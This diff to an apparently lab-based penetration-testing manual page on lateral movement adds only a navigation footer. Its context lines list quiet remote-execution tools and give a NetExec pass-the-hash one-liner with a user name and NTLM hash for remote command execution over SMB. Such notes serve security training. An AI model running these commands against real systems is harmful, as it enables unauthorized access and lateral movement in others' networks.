@@ -34,3 +34,8 @@ A semi-interactive shell (each command is a fresh process) running as the suppli
 ## ALTERNATIVE
 > [!TIP]
 > Other quiet execs: `impacket-atexec` (Task Scheduler), `impacket-dcomexec` (DCOM). NetExec one-liner: `nxc smb 172.16.5.25 -u forend -H 2b576acbe6bcfda7294d6bd18041b8fe -x "whoami" --exec-method wmiexec`.
+
+---
+> [!INFO] 🗂️ Navigation
+> Section hub → [[🗂️ LATERAL_HUB]]  ·  Manual home → [[README]]
+
